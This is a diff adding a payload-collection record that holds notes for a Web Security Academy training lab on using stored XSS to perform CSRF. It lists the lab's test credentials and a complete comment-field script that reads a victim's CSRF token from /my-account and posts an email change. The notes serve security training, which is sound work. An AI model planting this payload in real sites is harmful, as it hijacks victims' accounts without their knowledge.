@@ -1,0 +1,18 @@
+id: wsa/xss/lab-16/notes.txt
+title: Notes
+category: Payloads
+tool: null
+vuln_class: Xss
+tags:
+- wsa
+- xss
+source_repo: Web-Security-Academy-Series
+source_path: xss/lab-16/notes.txt
+source_url: https://github.com/LinuxUser255/Web-Security-Academy-Series/blob/main/xss/lab-16/notes.txt
+source_license: GPL-3.0-or-later
+upstream_hash: 8d1e189db9aaca0fd94ca0ee2814ddbbea0bd9c537ec8c8bc82f92d8cb1834e8
+ingest_hash: 8d1e189db9aaca0fd94ca0ee2814ddbbea0bd9c537ec8c8bc82f92d8cb1834e8
+canonical: false
+flagged_for_review: false
+pending_upstream_hash: ''
+body_md: "Lab #16 - Exploiting XSS to perform CSRF \n\nTarget Goal - Exploit stored XSS vulnerability in the blog comment functionality to perform a CSRF attack and change the email address of the victim user.\n\nCreds - wiener:peter\n\nAnalysis:\n\n<script>\nvar req = new XMLHttpRequest();\nreq.onload = handleResponse;\nreq.open('get', '/my-account', true);\nreq.send();\n\nfunction handleResponse(){\n    var token = this.responseText.match(/name=\"csrf\" value=\"(\\w+)\"/)[1];\n    var changeReq = new XMLHttpRequest();\n    changeReq.open('POST', '/my-account/change-email', true);\n    changeReq.send('csrf='+token+'&email=test3@test.ca')\n};\n</script>"
